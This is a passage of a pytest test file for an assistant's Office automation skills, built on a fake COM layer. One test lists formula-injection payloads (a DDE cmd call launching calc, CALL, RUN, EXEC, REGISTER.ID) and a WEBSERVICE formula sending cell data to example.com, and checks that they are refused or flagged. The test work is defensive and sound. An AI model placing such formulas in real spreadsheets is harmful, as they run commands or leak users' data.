@@ -1,0 +1,1221 @@
+"""The Office skills.
+
+Most tests run against a fake Office object model injected as the COM layer: no
+Office app is started, nothing is shown, no file outside ``tmp_path`` is touched.
+
+The tests marked "real Office" start their OWN invisible instances through
+``RealCom(private=True)`` (never the user's running Excel, Word or PowerPoint;
+Word and PowerPoint are skipped when they are already open, because Windows would
+hand back the user's instance), write only under ``tmp_path``, and quit those
+instances at the end. They skip when Office is not installed. Outlook is never
+used for real.
+"""
+from __future__ import annotations
+
+import asyncio
+import csv
+import ctypes
+import datetime as dt
+import sys
+import time
+from pathlib import Path
+from types import SimpleNamespace
+from typing import Any
+
+import pytest
+
+from vayke.skills import office
+from vayke.skills.base import REGISTRY, SkillContext
+from vayke.skills.runner import check_args
+
+
+def run(skill_name: str, ctx: SkillContext, /, **args: Any):
+    skill = REGISTRY[skill_name]
+    checked, error = check_args(skill.params, args)
+    assert not error, error
+    return asyncio.run(skill.run(checked, ctx))
+
+
+@pytest.fixture
+def ctx(tmp_path: Path) -> SkillContext:
+    (tmp_path / "Documents").mkdir()
+    return SkillContext(settings=None, home=tmp_path)
+
+
+# =========================================================================== a fake Office
+
+
+class FakeComError(Exception):
+    def __init__(self, hresult: int, text: str = "") -> None:
+        super().__init__(hresult, text)
+        self.hresult = hresult
+        self.details = (text, None, None, 0, None) if text else None
+
+
+class Collection:
+    def __init__(self, items: list) -> None:
+        self.items = items
+
+    @property
+    def Count(self) -> int:
+        return len(self.items)
+
+    def Item(self, i: int):
+        return self.items[i - 1]
+
+    def __iter__(self):
+        return iter(list(self.items))
+
+
+# ------------------------------------------------------------------ Excel
+
+
+class FakeFont:
+    def __init__(self, rng: "FakeRange") -> None:
+        self.__dict__["rng"] = rng
+
+    @property
+    def Bold(self) -> bool:
+        return all(cell in self.rng.sheet.bold for cell in self.rng.cells())
+
+    @Bold.setter
+    def Bold(self, value: bool) -> None:
+        for cell in self.rng.cells():
+            (self.rng.sheet.bold.add if value else self.rng.sheet.bold.discard)(cell)
+
+
+class FakeColumns:
+    def __init__(self, rng: "FakeRange") -> None:
+        self.rng = rng
+
+    @property
+    def Count(self) -> int:
+        return self.rng.nc
+
+    def AutoFit(self) -> None:
+        self.rng.sheet.autofit.append(self.rng.address)
+
+
+class FakeRange:
+    def __init__(self, sheet: "FakeSheet", r: int, c: int, nr: int, nc: int) -> None:
+        self.sheet, self.r, self.c, self.nr, self.nc = sheet, r, c, nr, nc
+
+    address = property(lambda self: office.range_address(self.r, self.c, self.nr, self.nc))
+    Row = property(lambda self: self.r)
+    Column = property(lambda self: self.c)
+    Rows = property(lambda self: SimpleNamespace(Count=self.nr))
+    Columns = property(lambda self: FakeColumns(self))
+    Font = property(lambda self: FakeFont(self))
+    Left = property(lambda self: 48.0 * (self.c - 1))
+    Top = property(lambda self: 15.0 * (self.r - 1))
+
+    def cells(self):
+        return [(r, c) for r in range(self.r, self.r + self.nr) for c in range(self.c, self.c + self.nc)]
+
+    def _get(self):
+        grid = tuple(tuple(self.sheet.grid.get((r, c)) for c in range(self.c, self.c + self.nc))
+                     for r in range(self.r, self.r + self.nr))
+        return grid[0][0] if (self.nr, self.nc) == (1, 1) else grid
+
+    @property
+    def Value2(self):
+        return self._get()
+
+    @Value2.setter
+    def Value2(self, value) -> None:
+        self.sheet.writes.append(self.address)
+        if isinstance(value, (list, tuple)):
+            assert len(value) == self.nr and all(len(row) == self.nc for row in value)
+            for i, row in enumerate(value):
+                for j, v in enumerate(row):
+                    self.sheet.set(self.r + i, self.c + j, v)
+        else:
+            for cell in self.cells():
+                self.sheet.set(*cell, value)
+
+    def Value(self):
+        return self._get()
+
+    @property
+    def Formula(self):
+        return self.sheet.formulas.get(self.address)
+
+    @Formula.setter
+    def Formula(self, value: str) -> None:
+        self.sheet.formulas[self.address] = value
+        for i, cell in enumerate(self.cells()):
+            self.sheet.set(*cell, float(i))  # stands in for the computed results
+
+    @property
+    def NumberFormat(self):
+        return self.sheet.formats.get(self.address)
+
+    @NumberFormat.setter
+    def NumberFormat(self, value: str) -> None:
+        self.sheet.formats[self.address] = value
+
+
+class FakeSort:
+    def __init__(self, sheet: "FakeSheet") -> None:
+        self.sheet, self.fields, self.range, self.Header, self.MatchCase = sheet, [], None, 2, True
+        self.SortFields = SimpleNamespace(Clear=self.fields.clear, Add=lambda key, on, order: self.fields.append((key, order)))
+
+    def SetRange(self, rng: FakeRange) -> None:
+        self.range = rng
+
+    def Apply(self) -> None:
+        rng, (key, order) = self.range, self.fields[0]
+        first = rng.r + (1 if self.Header == office._XL_YES else 0)
+        rows = [[self.sheet.grid.get((r, c)) for c in range(rng.c, rng.c + rng.nc)] for r in range(first, rng.r + rng.nr)]
+        k = key.c - rng.c
+        rows.sort(key=lambda row: (row[k] is None, row[k]), reverse=order == office._XL_DESCENDING)
+        for i, row in enumerate(rows):
+            for j, v in enumerate(row):
+                self.sheet.set(first + i, rng.c + j, v)
+        self.sheet.sorted = (key.address, order)
+
+
+class FakeChart:
+    def __init__(self, parent) -> None:
+        self.Parent, self.source, self.HasTitle, self.ChartType = parent, None, False, None
+        self.ChartTitle = SimpleNamespace(Text="")
+
+    def SetSourceData(self, rng: FakeRange) -> None:
+        self.source = rng.address
+
+
+class FakeSheet:
+    def __init__(self, book: "FakeBook", name: str) -> None:
+        self.book, self.Name = book, name
+        self.grid: dict[tuple[int, int], Any] = {}
+        self.writes: list[str] = []
+        self.formulas: dict[str, str] = {}
+        self.formats: dict[str, str] = {}
+        self.bold: set = set()
+        self.autofit: list[str] = []
+        self.tables: list = []
+        self.charts: list = []
+        self.sorted = None
+        self.Sort = FakeSort(self)
+
+    def set(self, r: int, c: int, v: Any) -> None:
+        if v is None:
+            self.grid.pop((r, c), None)
+        else:
+            self.grid[(r, c)] = v
+
+    def Range(self, address: str) -> FakeRange:
+        return FakeRange(self, *office.parse_range(address))
+
+    @property
+    def UsedRange(self) -> FakeRange:
+        if not self.grid:
+            return FakeRange(self, 1, 1, 1, 1)
+        rows = [r for r, _ in self.grid]
+        cols = [c for _, c in self.grid]
+        return FakeRange(self, min(rows), min(cols), max(rows) - min(rows) + 1, max(cols) - min(cols) + 1)
+
+    @property
+    def ListObjects(self):
+        sheet = self
+
+        class Tables(Collection):
+            def Add(self, source_type, rng, link, has_header):
+                table = SimpleNamespace(Name=f"Table{len(sheet.tables) + 1}", Range=rng, TableStyle="",
+                                        header=has_header, link=link)
+                sheet.tables.append(table)
+                return table
+
+        return Tables(self.tables)
+
+    @property
+    def Shapes(self):
+        sheet = self
+
+        def add_chart(style, kind, left, top, width, height):
+            shape = SimpleNamespace(Name=f"Chart {len(sheet.charts) + 1}", position=(left, top, width, height))
+            shape.Chart = FakeChart(shape)
+            shape.Chart.ChartType = kind
+            sheet.charts.append(shape)
+            return shape
+
+        return SimpleNamespace(AddChart2=add_chart)
+
+    def Activate(self) -> None:
+        self.book.ActiveSheet = self
+
+    def Copy(self) -> None:
+        app = self.book.app
+        copy = app.add_book()
+        copy.sheets[0].grid = dict(self.grid)
+        app.ActiveWorkbook = copy
+
+    def ExportAsFixedFormat(self, kind: int, path: str) -> None:
+        Path(path).write_text("pdf of one sheet")
+
+
+class FakeBook:
+    def __init__(self, app: "FakeExcel", name: str) -> None:
+        self.app, self.Name, self.Path, self.Saved = app, name, "", True
+        self.sheets = [FakeSheet(self, "Sheet1")]
+        self.ActiveSheet = self.sheets[0]
+        self.saved_as: list = []
+
+    FullName = property(lambda self: str(Path(self.Path) / self.Name) if self.Path else self.Name)
+    Windows = property(lambda self: Collection([SimpleNamespace(Hwnd=4242)]))
+
+    @property
+    def Worksheets(self):
+        book = self
+
+        class Sheets(Collection):
+            def Add(self, before, after):
+                sheet = FakeSheet(book, f"Sheet{len(book.sheets) + 1}")
+                book.sheets.insert(book.sheets.index(after) + 1, sheet)
+                return sheet
+
+        return Sheets(self.sheets)
+
+    def SaveAs(self, path: str, file_format: int) -> None:
+        if file_format in (office._XL_CSV_UTF8, office._XL_CSV):
+            with open(path, "w", newline="", encoding="utf-8") as fh:
+                rng = self.ActiveSheet.UsedRange
+                csv.writer(fh).writerows([list(row) for row in rng.Value()])
+        else:
+            Path(path).write_text("xlsx")
+        self.saved_as.append((path, file_format, self.app.DisplayAlerts))
+        self.Path, self.Name = str(Path(path).parent), Path(path).name
+
+    def ExportAsFixedFormat(self, kind: int, path: str) -> None:
+        Path(path).write_text("pdf")
+
+    def Save(self) -> None:
+        self.saved_as.append(("in place", None, self.app.DisplayAlerts))
+
+    def Close(self, save_changes) -> None:
+        self.app.books.remove(self)
+        if self.app.ActiveWorkbook is self:
+            self.app.ActiveWorkbook = self.app.books[-1] if self.app.books else None
+
+    def Activate(self) -> None:
+        self.app.ActiveWorkbook = self
+
+
+class FakeExcel:
+    def __init__(self, busy: int = 0) -> None:
+        self.busy = busy  # how many calls are rejected first, like Excel in cell-edit mode
+        self.Visible, self.UserControl, self.ScreenUpdating, self.DisplayAlerts = False, False, True, True
+        self.AutomationSecurity, self.WindowState, self.Hwnd = 1, office._XL_NORMAL, 4242
+        self.books: list[FakeBook] = []
+        self.ActiveWorkbook: FakeBook | None = None
+        self.opened: list = []
+        self.WorksheetFunction = SimpleNamespace(CountA=lambda rng: sum(1 for cell in rng.cells() if cell in rng.sheet.grid))
+
+    @property
+    def Name(self) -> str:
+        if self.busy:
+            self.busy -= 1
+            raise FakeComError(0x80010001)
+        return "Microsoft Excel"
+
+    def add_book(self, name: str | None = None) -> FakeBook:
+        book = FakeBook(self, name or f"Book{len(self.books) + 1}")
+        self.books.append(book)
+        self.ActiveWorkbook = book
+        return book
+
+    @property
+    def Workbooks(self):
+        app = self
+
+        class Books(Collection):
+            def Add(self):
+                return app.add_book()
+
+            def Open(self, path, update_links):
+                app.opened.append((path, update_links, app.AutomationSecurity))
+                book = app.add_book(Path(path).name)
+                book.Path = str(Path(path).parent)
+                return book
+
+        return Books(self.books)
+
+
+# ------------------------------------------------------------------ Word
+
+
+class FakeDoc:
+    def __init__(self, app: "FakeWord", name: str) -> None:
+        self.app, self.Name, self.Path = app, name, ""
+        self.paras: list[list] = [["", -1]]  # [text, style]; a new document has one empty paragraph
+        self.find_calls: list = []
+        self.saved: list = []
+
+    FullName = property(lambda self: str(Path(self.Path) / self.Name) if self.Path else self.Name)
+
+    def _text(self) -> str:
+        return "".join(p[0] + "\r" for p in self.paras)
+
+    def _set_text(self, text: str, keep_styles: int = 0) -> None:
+        old = self.paras
+        parts = text.split("\r")
+        self.paras = [[t, old[i][1] if i < keep_styles else old[-1][1]] for i, t in enumerate(parts)]
+
+    @property
+    def Content(self):
+        doc = self
+
+        class Content:
+            @property
+            def End(self):
+                return len(doc._text())
+
+            @property
+            def Text(self):
+                return doc._text()
+
+            @Text.setter
+            def Text(self, value):
+                doc._set_text(value)
+
+            def InsertAfter(self, text):
+                n = len(doc.paras)
+                doc._set_text(doc._text()[:-1] + text, keep_styles=n)
+
+            @property
+            def Find(self):
+                def execute(find, case, whole, wild, sounds, forms, forward, wrap, fmt_, repl, mode):
+                    doc.find_calls.append((find, case, whole, repl, mode))
+                    for p in doc.paras:
+                        p[0] = p[0].replace(find.replace("^^", "^"), repl.replace("^^", "^"))
+                    return True
+
+                return SimpleNamespace(ClearFormatting=lambda: None, Execute=execute,
+                                       Replacement=SimpleNamespace(ClearFormatting=lambda: None))
+
+        return Content()
+
+    def _start(self, i: int) -> int:
+        return sum(len(p[0]) + 1 for p in self.paras[: i - 1])
+
+    @property
+    def Paragraphs(self):
+        doc = self
+
+        class Para:
+            def __init__(self, i):
+                self.i = i
+                self.Range = SimpleNamespace(Start=doc._start(i))
+
+            @property
+            def Style(self):
+                return doc.paras[self.i - 1][1]
+
+            @Style.setter
+            def Style(self, value):
+                doc.paras[self.i - 1][1] = value
+
+        class Paras:
+            Count = len(doc.paras)
+
+            def Item(self, i):
+                return Para(i)
+
+        return Paras()
+
+    def Range(self, start: int, end: int):
+        doc = self
+
+        class R:
+            def __setattr__(self, name, value):
+                assert name == "Style"
+                for i in range(1, len(doc.paras) + 1):
+                    if doc._start(i) >= start:
+                        doc.paras[i - 1][1] = value
+
+        return R()
+
+    def SaveAs2(self, path, file_format):
+        Path(path).write_text("docx")
+        self.saved.append((path, file_format, self.app.DisplayAlerts))
+        self.Path, self.Name = str(Path(path).parent), Path(path).name
+
+    def ExportAsFixedFormat(self, path, file_format):
+        Path(path).write_text("pdf")
+        self.saved.append((path, file_format, self.app.DisplayAlerts))
+
+    def Save(self):
+        self.saved.append(("in place", None, self.app.DisplayAlerts))
+
+    def Activate(self):
+        self.app.ActiveDocument = self
+
+
+class FakeWord:
+    def __init__(self) -> None:
+        self.Name, self.Visible, self.DisplayAlerts, self.AutomationSecurity = "Microsoft Word", False, -1, 1
+        self.docs: list[FakeDoc] = []
+        self.ActiveDocument = None
+        self.ActiveWindow = SimpleNamespace(Hwnd=777, WindowState=0)
+        self.activated = 0
+
+    def Activate(self):
+        self.activated += 1
+
+    @property
+    def Documents(self):
+        app = self
+
+        class Docs(Collection):
+            def Add(self):
+                doc = FakeDoc(app, f"Document{len(app.docs) + 1}")
+                app.docs.append(doc)
+                app.ActiveDocument = doc
+                return doc
+
+        return Docs(self.docs)
+
+
+# ------------------------------------------------------------------ PowerPoint and Outlook
+
+
+class FakePowerPoint:
+    def __init__(self) -> None:
+        self.Name, self.Visible, self.DisplayAlerts, self.HWND = "Microsoft PowerPoint", 0, 2, 999
+        self.decks: list = []
+        self.ActivePresentation = None
+
+    @property
+    def Presentations(self):
+        app = self
+
+        class Decks(Collection):
+            def Add(self, with_window):
+                slides: list = []
+
+                def add_slide(index, layout):
+                    holders = [SimpleNamespace(TextFrame=SimpleNamespace(TextRange=SimpleNamespace(Text="")))
+                               for _ in range(2)]
+                    slide = SimpleNamespace(layout=layout, Shapes=SimpleNamespace(Placeholders=Collection(holders)))
+                    slides.insert(index - 1, slide)
+                    return slide
+
+                deck = SimpleNamespace(Name=f"Presentation{len(app.decks) + 1}", Path="", with_window=with_window,
+                                       slides=slides, Slides=SimpleNamespace(Add=add_slide))
+                app.decks.append(deck)
+                app.ActivePresentation = deck
+                return deck
+
+        return Decks(self.decks)
+
+
+class FakeMail:
+    def __init__(self) -> None:
+        self.To = self.CC = self.BCC = self.Subject = self.Body = ""
+        self.files: list[str] = []
+        self.Attachments = SimpleNamespace(Add=self.files.append)
+        self.displayed = None
+        self.GetInspector = SimpleNamespace(Activate=lambda: None)
+
+    def Display(self, modal):
+        self.displayed = modal
+
+    def Send(self):  # pragma: no cover - the skill must never get here
+        raise AssertionError("a draft was sent")
+
+
+class FakeOutlook:
+    Name = "Outlook"
+
+    def __init__(self) -> None:
+        self.mails: list[FakeMail] = []
+
+    def CreateItem(self, kind):
+        assert kind == 0
+        mail = FakeMail()
+        self.mails.append(mail)
+        return mail
+
+
+class FakeCom(office.ComLayer):
+    """Runs jobs inline; ``running`` are the user's open apps, ``factories`` start new ones."""
+
+    def __init__(self, **running: Any) -> None:
+        self.running: dict[str, Any] = {getattr(office, k.upper()): v for k, v in running.items()}
+        self.factories = {office.EXCEL: FakeExcel, office.WORD: FakeWord, office.POWERPOINT: FakePowerPoint,
+                          office.OUTLOOK: FakeOutlook}
+        self.not_installed: set[str] = set()
+        self.created: list[str] = []
+        self.fronted: list[int] = []
+        self.calls = 0
+
+    def call(self, fn, timeout):
+        self.calls += 1
+        return fn()
+
+    def active(self, progid):
+        if progid in self.not_installed:
+            raise FakeComError(0x800401F3)
+        return self.running.get(progid)
+
+    def create(self, progid):
+        if progid in self.not_installed:
+            raise FakeComError(0x800401F3)
+        app = self.factories[progid]()
+        self.running[progid] = app
+        self.created.append(progid)
+        return app
+
+    def front(self, hwnd):
+        self.fronted.append(hwnd)
+
+
+@pytest.fixture
+def com():
+    layer = FakeCom()
+    previous = office.use_com_layer(layer)
+    yield layer
+    office.use_com_layer(previous)
+
+
+# =========================================================================== registration and schemas
+
+
+def test_skills_are_registered_with_strict_schemas():
+    names = {n for n in REGISTRY if n.startswith("office.")}
+    assert {"office.excel_new", "office.excel_open", "office.excel_fill", "office.excel_read",
+            "office.excel_formula_column", "office.excel_table", "office.excel_sort", "office.excel_chart",
+            "office.excel_save", "office.excel_list", "office.word_new", "office.word_open", "office.word_append",
+            "office.word_replace", "office.word_save", "office.ppt_new", "office.ppt_save",
+            "office.outlook_draft"} <= names
+    for name in names:
+        skill = REGISTRY[name]
+        assert skill.group == "office" and skill.summary and skill.params["type"] == "object"
+        assert skill.params["additionalProperties"] is False, name
+    assert not any("send" in n for n in names)  # nothing here sends mail
+
+
+def test_summaries_say_which_excel_skill_to_use():
+    assert "NEW" in REGISTRY["office.excel_new"].summary and "office.excel_fill" in REGISTRY["office.excel_new"].summary
+    assert "ALREADY OPEN" in REGISTRY["office.excel_fill"].summary
+    assert "office.excel_new" in REGISTRY["office.excel_fill"].summary
+
+
+def test_runner_accepts_the_shapes_the_model_sends():
+    params = REGISTRY["office.excel_new"].params
+    for args in ({"generate": True}, {"generate": "sales"}, {"columns": ["name", "email", "city", "age"]},
+                 {"generate": {"kind": "customers", "rows": 10}, "columns": ["name", "email"]},
+                 {"values": [["Name", "Age"], ["Ana", 31]], "sheet": "People"}):
+        assert check_args(params, args)[1] == "", args
+    assert "no \"bogus\"" in check_args(params, {"bogus": 1})[1]
+    assert check_args(params, {"generate": {"kind": "customers", "extra": 1}})[1]
+
+
+# =========================================================================== range maths and values
+
+
+def test_columns_and_cells():
+    assert [office.col_number(x) for x in ("A", "z", "AA", "AZ", "BA", "XFD")] == [1, 26, 27, 52, 53, 16384]
+    assert [office.col_letters(n) for n in (1, 26, 27, 52, 53, 702, 703, 16384)] == \
+        ["A", "Z", "AA", "AZ", "BA", "ZZ", "AAA", "XFD"]
+    assert office.parse_cell("B3") == (3, 2)
+    assert office.parse_cell("$c$10") == (10, 3)
+    for bad in ("", "3B", "A0", "XFE1", "A1048577", "A1:B2", "Sheet1!A1"):
+        with pytest.raises(office.OfficeError):
+            office.parse_cell(bad)
+
+
+def test_ranges():
+    assert office.range_address(1, 1, 51, 4) == "A1:D51"
+    assert office.range_address(3, 2, 1, 1) == "B3"
+    assert office.range_address(5, 26, 2, 2) == "Z5:AA6"
+    assert office.parse_range("A1:D51") == (1, 1, 51, 4)
+    assert office.parse_range("D51:A1") == (1, 1, 51, 4)
+    assert office.parse_range("c5") == (5, 3, 1, 1)
+    with pytest.raises(office.OfficeError):
+        office.range_address(1048576, 1, 2, 1)  # past the last row
+    with pytest.raises(office.OfficeError):
+        office.range_address(1, 16384, 1, 2)  # past the last column
+    with pytest.raises(office.OfficeError):
+        office.parse_range("Sheet1!A1:B2")
+
+
+def test_values_are_rectangular_and_typed():
+    rows = office.normalize_rows([["Name", "Age", "Active"], ["Ana", 31], ["Omar", 2.5, True, None]])
+    assert rows == [["Name", "Age", "Active", None], ["Ana", 31, None, None], ["Omar", 2.5, True, None]]
+    assert office.normalize_rows([["007", "12345678901234567", 3_000_000_000, 10**16]])[0] == \
+        ["'007", "'12345678901234567", 3e9, "'" + str(10**16)]
+    assert office.normalize_rows([[dt.date(2024, 3, 1)]]) == [[dt.datetime(2024, 3, 1)]]
+    for bad in ([], [[{"a": 1}]], [[float("nan")]], [["x" * 40000]], "text"):
+        with pytest.raises(office.OfficeError):
+            office.normalize_rows(bad)
+    with pytest.raises(office.OfficeError):
+        office.normalize_rows([[0] * 600])
+
+
+def test_cells_for_the_model():
+    assert office._cell_out(3.0) == 3 and office._cell_out(2.5) == 2.5
+    assert office._cell_out(dt.datetime(2024, 3, 1)) == "2024-03-01"
+    assert office._cell_out(dt.datetime(2024, 3, 1, 9, 30)) == "2024-03-01T09:30"
+    assert office._cell_out("x" * 600).endswith("...")
+    error_cell = SimpleNamespace(vt=10, _=SimpleNamespace(scode=0x800A07D7))
+    assert office._cell_out(error_cell) == "#DIV/0!"
+    assert office._as_2d(5) == ((5,),)
+    assert office._as_2d(((1, 2),)) == ((1, 2),)
+
+
+# =========================================================================== dummy data
+
+
+def test_generate_is_deterministic_and_shaped():
+    rows, formats = office.generate_rows("customers", 50)
+    assert len(rows) == 51 and rows[0] == ["Name", "Email", "Age", "City", "Joined", "Spent"]
+    assert rows == office.generate_rows("customers", 50)[0]
+    assert rows != office.generate_rows("customers", 50, seed=2)[0]
+    assert all(r[1].endswith("@example.com") for r in rows[1:])
+    assert formats == {4: "yyyy-mm-dd", 5: "#,##0.00"}
+    for kind in office.GENERATE_KINDS:
+        rows, _ = office.generate_rows(kind, 3)
+        assert len(rows) == 4 and len({len(r) for r in rows}) == 1
+
+
+def test_generate_columns_pick_and_order():
+    rows, formats = office.generate_rows("", 3, columns=["name", "email", "city", "age"])
+    assert rows[0] == ["Name", "Email", "City", "Age"] and formats == {}
+    assert isinstance(rows[1][3], int)
+    rows, formats = office.generate_rows("sales", 2, top=3, left=2, columns=["product", "qty", "price", "total"])
+    assert rows[0] == ["Product", "Units", "Unit Price", "Total"]
+    assert rows[1][3] == "=C4*D4" and rows[2][3] == "=C5*D5"  # the formula follows the chosen columns
+    assert formats == {2: "#,##0.00", 3: "#,##0.00"}
+    rows, _ = office.generate_rows("sales", 1, columns=["product", "total"])
+    assert isinstance(rows[1][1], float)  # no Units column to point at: a plain number
+    with pytest.raises(office.OfficeError, match="no favourite colour column"):
+        office.resolve_generate(True, ["name", "favourite colour"])
+
+
+def test_generate_accepts_true_and_kind_names():
+    assert office.resolve_generate(True) == ("customers", 10, 1, ["Name", "Email", "Age", "City", "Joined", "Spent"])
+    assert office.resolve_generate("staff")[0] == "employees"
+    assert office.resolve_generate({}, ["product", "category", "stock"])[0] == "products"
+    assert office.resolve_generate({"kind": "sales", "rows": 7, "seed": 3})[:3] == ("sales", 7, 3)
+    for bad in (5, [1], {"kind": "planets"}, {"rows": 0}, {"rows": 99999}):
+        with pytest.raises(office.OfficeError):
+            office.resolve_generate(bad)
+
+
+# =========================================================================== risks
+
+
+def _risk(name: str, ctx: SkillContext, **args):
+    return REGISTRY[name].risk(args, ctx)
+
+
+def test_creating_and_filling_is_safe(ctx):
+    assert _risk("office.excel_new", ctx, generate=True).level == "safe"
+    assert _risk("office.excel_fill", ctx, values=[["a", "=SUM(B1:B3)"]]).level == "safe"
+    assert _risk("office.word_new", ctx, text="hi").level == "safe"
+    assert _risk("office.ppt_new", ctx, slides=[{"title": "x"}]).level == "safe"
+    assert _risk("office.outlook_draft", ctx, to=["a@example.com"], subject="hi").level == "safe"
+
+
+def test_writing_over_data_needs_a_yes(ctx):
+    r = _risk("office.excel_fill", ctx, values=[["a"]], replace=True)
+    assert (r.level, r.kind) == ("confirm", "files")
+    r = _risk("office.excel_formula_column", ctx, header="T", formula="=A2", replace=True)
+    assert (r.level, r.kind) == ("confirm", "files")
+
+
+def test_formulas_that_run_things_are_refused(ctx):
+    for bad in ("=cmd|' /C calc'!A0", "=CALL(\"user32\",\"x\")", "=RUN(\"macro\")", "+cmd|'/c x'!A1",
+                "=EXEC(\"calc\")", "=REGISTER.ID(\"a\",\"b\")"):
+        r = _risk("office.excel_fill", ctx, values=[["x", bad]])
+        assert (r.level, r.kind) == ("deny", "command"), bad
+    assert _risk("office.excel_new", ctx, values=[["=RUN(\"m\")"]]).level == "deny"
+    assert _risk("office.excel_formula_column", ctx, header="H", formula="=RUN(\"m\")").level == "deny"
+    r = _risk("office.excel_fill", ctx, values=[["=WEBSERVICE(\"https://example.com/?\"&A1)"]])
+    assert (r.level, r.kind) == ("confirm", "network")
+    assert _risk("office.excel_fill", ctx, values=[["=A1|B1", "a|b!c"]]).level == "safe"  # not a formula / no DDE
+
+
+def test_save_risks(ctx, tmp_path):
+    docs = tmp_path / "Documents"
+    for name, ext in (("office.excel_save", "xlsx"), ("office.word_save", "docx"), ("office.ppt_save", "pptx")):
+        assert _risk(name, ctx, path=f"new.{ext}").level == "safe"
+        (docs / f"old.{ext}").write_text("x")
+        r = _risk(name, ctx, path=f"old.{ext}")
+        assert (r.level, r.kind) == ("confirm", "files")
+        r = _risk(name, ctx)  # in place: over the file on disk
+        assert (r.level, r.kind) == ("confirm", "files")
+    (docs / "old.pdf").write_text("x")
+    assert _risk("office.excel_save", ctx, path="old", format="pdf").level == "confirm"
+    windir = Path(office.os.environ.get("SystemRoot", r"C:\Windows"))
+    r = _risk("office.excel_save", ctx, path=str(windir / "x.xlsx"))
+    assert (r.level, r.kind) == ("confirm", "system")
+
+
+def test_save_targets(ctx, tmp_path):
+    docs = tmp_path / "Documents"
+    allowed = office._EXCEL_SAVE_TYPES
+    assert office._save_target("report", None, ctx, allowed) == (docs / "report.xlsx", "xlsx")
+    assert office._save_target("report", "csv", ctx, allowed) == (docs / "report.csv", "csv")
+    assert office._save_target("Desktop\\r.PDF", None, ctx, allowed) == (tmp_path / "Desktop" / "r.PDF", "pdf")
+    for path, kind in (("r.xlsx", "csv"), ("r.xlsm", None), ("r.xlsx", "xlsm")):
+        with pytest.raises(office.OfficeError):
+            office._save_target(path, kind, ctx, allowed)
+
+
+def test_describe_is_one_sentence():
+    assert REGISTRY["office.excel_new"].describe({"generate": True}) == \
+        "Create a new Excel workbook filled with 10 rows of dummy customers (Name, Email, Age, City, Joined, Spent)."
+    assert REGISTRY["office.excel_new"].describe({}) == "Create a new Excel workbook."
+    assert REGISTRY["office.excel_fill"].describe({"values": [[1, 2], [3]], "sheet": "S"}) == \
+        "Fill 2 rows x 2 columns from A1 on sheet S of the active workbook in Excel."
+    assert "without sending" in REGISTRY["office.outlook_draft"].describe({"to": ["a@example.com"], "subject": "Hi"})
+
+
+# =========================================================================== Excel, with the fake
+
+
+def test_new_workbook_filled_in_one_call(com, ctx):
+    r = run("office.excel_new", ctx, generate=True, sheet="Customers")
+    assert r.ok, r.summary
+    assert r.summary == "Created Book1 and filled A1:F11 on Customers."
+    app = com.running[office.EXCEL]
+    assert com.created == [office.EXCEL] and app.Visible and app.UserControl  # started here, handed to the user
+    ws = app.books[0].sheets[0]
+    assert ws.Name == "Customers" and ws.writes == ["A1:F11"]  # one Value2 assignment for every cell
+    assert ws.grid[(1, 1)] == "Name" and (1, 6) in ws.bold and (2, 1) not in ws.bold
+    assert ws.formats == {"E2:E11": "yyyy-mm-dd", "F2:F11": "#,##0.00"}
+    assert ws.autofit == ["A1:F11"] and com.fronted == [4242]
+    assert r.data["rows"] == 11 and r.data["columns"] == 6 and "values" not in r.data
+
+
+def test_new_workbook_with_chosen_columns(com, ctx):
+    r = run("office.excel_new", ctx, generate={"rows": 5}, columns=["name", "email", "city", "age"])
+    assert r.ok and r.data["range"] == "A1:D6"
+    ws = com.running[office.EXCEL].books[0].sheets[0]
+    assert [ws.grid[(1, c)] for c in range(1, 5)] == ["Name", "Email", "City", "Age"]
+
+
+def test_new_workbook_without_data(com, ctx):
+    r = run("office.excel_new", ctx)
+    assert r.ok and r.summary == "Created Book1 with sheet Sheet1 in Excel."
+    assert com.running[office.EXCEL].books[0].sheets[0].writes == []
+
+
+def test_excel_new_uses_the_running_excel(com, ctx):
+    users = FakeExcel()
+    users.Visible = True
+    users.add_book("Budget.xlsx")
+    com.running[office.EXCEL] = users
+    r = run("office.excel_new", ctx, values=[["a", 1]])
+    assert r.ok and com.created == [] and len(users.books) == 2
+    assert users.books[0].sheets[0].grid == {}  # the user's workbook is untouched
+
+
+def test_fill_the_active_workbook_and_refuse_overwrite(com, ctx):
+    app = FakeExcel()
+    book = app.add_book("Budget.xlsx")
+    book.sheets[0].set(2, 2, "keep me")
+    com.running[office.EXCEL] = app
+    values = [["Item", "Cost"], ["Rent", 900], ["Food", 300]]
+    r = run("office.excel_fill", ctx, values=values)
+    assert not r.ok and "already has data" in r.summary and "replace" in r.summary
+    assert book.sheets[0].grid == {(2, 2): "keep me"} and book.sheets[0].writes == []
+    r = run("office.excel_fill", ctx, values=values, start="D1")
+    assert r.ok and r.summary == "Filled D1:E3 on Sheet1 of Budget.xlsx."
+    r = run("office.excel_fill", ctx, values=values, replace=True)
+    assert r.ok and book.sheets[0].grid[(2, 2)] == 900
+    assert com.created == [] and com.fronted == []  # the user's own window is left where it is
+
+
+def test_fill_a_named_workbook_and_a_new_sheet(com, ctx):
+    app = FakeExcel()
+    app.add_book("Budget.xlsx")
+    other = app.add_book("Report.xlsx")
+    app.ActiveWorkbook = app.books[0]
+    com.running[office.EXCEL] = app
+    r = run("office.excel_fill", ctx, workbook="report", sheet="Q1", values=[[1, 2]])
+    assert r.ok and r.data["sheet"] == "Q1" and r.data["workbook"] == "Report.xlsx"
+    assert [s.Name for s in other.sheets] == ["Sheet1", "Q1"] and other.ActiveSheet.Name == "Q1"
+    r = run("office.excel_fill", ctx, workbook="Nope.xlsx", values=[[1]])
+    assert not r.ok and r.summary == "No open workbook is called Nope.xlsx."
+    r = run("office.excel_fill", ctx, sheet="bad/name", values=[[1]])
+    assert not r.ok and "sheet name" in r.summary
+
+
+def test_fill_needs_values_or_generate(com, ctx):
+    r = run("office.excel_fill", ctx)
+    assert not r.ok and "generate" in r.summary
+    r = run("office.excel_fill", ctx, values=[[1]], generate=True)
+    assert not r.ok and "not both" in r.summary
+    r = run("office.excel_fill", ctx, values=[[1]], columns=["name"])
+    assert not r.ok and "columns" in r.summary
+    assert com.calls == 0  # nothing reached Excel
+
+
+def test_fill_starts_excel_when_nothing_is_open(com, ctx):
+    r = run("office.excel_fill", ctx, generate={"kind": "products", "rows": 3})
+    assert r.ok and r.data["new_workbook"] and com.created == [office.EXCEL]
+
+
+def test_busy_excel_is_retried_then_reported(com, ctx, monkeypatch):
+    monkeypatch.setattr(office, "BUSY_WAIT_S", 2.0)
+    app = FakeExcel(busy=2)
+    app.add_book()
+    com.running[office.EXCEL] = app
